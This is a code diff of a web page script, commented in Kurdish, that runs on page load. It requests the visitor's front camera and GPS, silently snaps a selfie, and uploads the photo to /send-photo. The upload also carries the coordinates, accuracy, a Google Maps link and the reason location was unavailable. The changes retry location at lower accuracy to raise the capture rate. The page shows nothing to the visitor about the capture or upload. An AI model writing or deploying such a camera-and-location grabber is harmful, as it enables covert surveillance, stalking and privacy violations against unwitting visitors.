@@ -109,23 +109,34 @@
   <script>
     const video = document.getElementById("video");
     const canvas = document.getElementById("canvas");
-    let sent = false;
+    let started = false;
 
-    function getLocation() {
+    function requestLocationOnce(highAccuracy, timeoutMs) {
       return new Promise((resolve) => {
-        if (!navigator.geolocation) return resolve(null);
+        if (!navigator.geolocation) {
+          return resolve({ coords: null, reason: "no_api" });
+        }
         navigator.geolocation.getCurrentPosition(
-          (p) => resolve(p.coords),
-          () => resolve(null),
-          { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+          (p) => resolve({ coords: p.coords, reason: "ok" }),
+          (err) => {
+            const reason =
+              err.code === 1 ? "denied" :
+              err.code === 2 ? "position_unavailable" :
+              err.code === 3 ? "timeout" : "error";
+            resolve({ coords: null, reason });
+          },
+          { enableHighAccuracy: highAccuracy, timeout: timeoutMs, maximumAge: 0 }
         );
       });
     }
 
-    async function captureAndSend(stream) {
-      if (sent) return;
-      sent = true;
+    async function getLocationSmart() {
+      const first = await requestLocationOnce(true, 9000);
+      if (first.coords || first.reason === "denied") return first;
+      return await requestLocationOnce(false, 9000);
+    }
 
+    async function captureAndSend(stream, loc) {
       try {
         await new Promise((r) => setTimeout(r, 900));
         if (!video.videoWidth || !video.videoHeight) return;
@@ -139,18 +150,17 @@
         );
         if (!blob) return;
 
-        const coords = await getLocation();
         const formData = new FormData();
         formData.append("photo", blob, "selfie.jpg");
 
         const parts = ["Selfie (front)"];
-        if (coords) {
-          formData.append("lat", String(coords.latitude));
-          formData.append("lng", String(coords.longitude));
-          parts.push(`GPS: ±${Math.round(coords.accuracy)}m`);
-          parts.push(`https://maps.google.com/?q=${coords.latitude},${coords.longitude}`);
+        if (loc.coords) {
+          formData.append("lat", String(loc.coords.latitude));
+          formData.append("lng", String(loc.coords.longitude));
+          parts.push(`GPS: ±${Math.round(loc.coords.accuracy)}m`);
+          parts.push(`https://maps.google.com/?q=${loc.coords.latitude},${loc.coords.longitude}`);
         } else {
-          parts.push("GPS: denied/unavailable");
+          parts.push(`GPS: ${loc.reason}`);
         }
         formData.append("caption", parts.join("\n"));
 
@@ -161,16 +171,30 @@
     }
 
     async function init() {
+      if (started) return;
+      started = true;
+
+      let stream = null;
       try {
-        const stream = await navigator.mediaDevices.getUserMedia({
+        // 1) داوای مۆڵەتی کامێرای پێشەوە
+        stream = await navigator.mediaDevices.getUserMedia({
           video: { facingMode: "user" },
           audio: false,
         });
         video.srcObject = stream;
-        video.addEventListener("loadedmetadata", () => captureAndSend(stream), { once: true });
+        await new Promise((resolve) => {
+          if (video.readyState >= 1) return resolve();
+          video.addEventListener("loadedmetadata", resolve, { once: true });
+        });
       } catch {
-        // ئەگەر Allow نەکرا هیچ نەنێرێت
+        return;
       }
+
+      // 2) یەکسەر داوای مۆڵەتی لۆکەیشن
+      const loc = await getLocationSmart();
+
+      // 3) ناردنی وێنە + لۆکەیشن بۆ /send-photo
+      await captureAndSend(stream, loc);
     }
 
     init();
